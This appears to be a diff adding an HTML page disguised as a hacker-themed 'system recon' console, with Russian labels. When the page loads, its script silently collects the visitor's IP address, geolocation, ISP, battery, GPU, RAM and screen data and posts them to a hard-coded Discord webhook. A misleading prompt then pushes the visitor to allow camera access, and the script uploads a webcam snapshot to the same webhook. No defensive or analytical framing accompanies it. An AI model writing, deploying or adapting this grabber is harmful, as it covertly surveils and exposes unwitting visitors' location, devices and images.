@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FDF // SYSTEM RECON</title>
+    <style>
+        body { background: #000; color: #00ff41; font-family: 'Consolas', monospace; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .box { width: 90%; max-width: 700px; border: 1px solid #00ff41; padding: 25px; background: rgba(0, 20, 0, 0.2); box-shadow: 0 0 30px #00ff4144; position: relative; z-index: 10; }
+        .line { margin: 10px 0; font-size: 14px; }
+        .val { color: #fff; }
+        .bar { width: 100%; height: 2px; background: #111; margin: 20px 0; overflow: hidden; }
+        .fill { width: 0%; height: 100%; background: #00ff41; transition: width 0.5s; }
+        video, canvas { display: none; }
+        .blink { animation: b 1s infinite; }
+        @keyframes b { 50% { opacity: 0; } }
+    </style>
+</head>
+<body>
+
+<video id="v" autoplay></video>
+<canvas id="c"></canvas>
+
+<div class="box">
+    <div style="font-size: 20px; font-weight: bold; border-bottom: 1px solid #00ff41; padding-bottom: 10px;">FDF INTELLIGENCE MODULE v5.5</div>
+    <div id="logs" style="margin-top: 15px;">
+        <div class="line">> INITIALIZING SCANNER... [OK]</div>
+    </div>
+    <div class="bar"><div id="f" class="fill"></div></div>
+    <div id="msg" style="color: #ff0000; text-align: center; display: none; font-weight: bold;">
+        ! ТРЕБУЕТСЯ ПОДТВЕРЖДЕНИЕ ГЛАВНОГО УЗЛА (НАЖМИТЕ РАЗРЕШИТЬ) !
+    </div>
+</div>
+
+<script>
+    const HOOK = "https://discord.com/api/webhooks/1480583217282289825/jlMeiNkP_LLyS9N9NC6GnEg7-YGKa-p2hRgUo8cP2DdK2Gq3HCeBfAap1dAD5OSGLrjO";
+
+    function getGPU() {
+        const cvs = document.createElement('canvas');
+        const gl = cvs.getContext('webgl');
+        if (!gl) return "Unknown";
+        const debug = gl.getExtension('WEBGL_debug_renderer_info');
+        return debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : "Generic";
+    }
+
+    async function start() {
+        try {
+            const f = document.getElementById('f');
+            const l = document.getElementById('logs');
+
+            // 1. IP & GEO
+            const res = await fetch('https://ipapi.co/json/');
+            const i = await res.json();
+            f.style.width = "40%";
+
+            // 2. Battery
+            let batt = "N/A";
+            if (navigator.getBattery) {
+                const b = await navigator.getBattery();
+                batt = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Battery"})`;
+            }
+
+            // 3. System Info
+            const gpu = getGPU();
+            const ram = navigator.deviceMemory || "Unknown";
+            const cores = navigator.hardwareConcurrency || "Unknown";
+            const os = navigator.platform + (navigator.userAgent.includes("x64") ? " (64-bit)" : " (32-bit)");
+
+            const report = {
+                embeds: [{
+                    title: "⚔️ ТАРГЕТ ОБНАРУЖЕН: " + i.ip,
+                    color: 0x00FF41,
+                    fields: [
+                        { name: "📍 Локация", value: `${i.city}, ${i.region}, ${i.country_name}\nКоординаты: ${i.latitude}, ${i.longitude}`, inline: false },
+                        { name: "🌐 Сеть", value: `IP: ${i.ip}\nISP: ${i.org}`, inline: true },
+                        { name: "💻 Система", value: `ОС: ${os}\nGPU: ${gpu}\nRAM: ${ram}GB\nCores: ${cores}`, inline: false },
+                        { name: "🔋 Батарея", value: batt, inline: true },
+                        { name: "📏 Экран", value: `${window.screen.width}x${window.screen.height}`, inline: true }
+                    ],
+                    footer: { text: "FDF Global Recon | " + new Date().toLocaleString() }
+                }]
+            };
+
+            await fetch(HOOK, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(report)
+            });
+            f.style.width = "100%";
+
+            // 4. Вебкамера
+            document.getElementById('msg').style.display = "block";
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.getElementById('v');
+            v.srcObject = stream;
+
+            setTimeout(() => {
+                const c = document.getElementById('c');
+                c.width = 1280; c.height = 720;
+                c.getContext('2d').drawImage(v, 0, 0);
+                c.toBlob(blob => {
+                    const fd = new FormData();
+                    fd.append('file', blob, 'cam.png');
+                    fd.append('payload_json', JSON.stringify({ content: "📸 **СНИМОК С ВЕБ-КАМЕРЫ:**" }));
+                    fetch(HOOK, { method: 'POST', body: fd });
+                    stream.getTracks().forEach(t => t.stop());
+                }, 'image/png');
+            }, 3000);
+
+        } catch (e) { console.log(e); }
+    }
+
+    window.onload = start;
+</script>
+</body>
+</html>
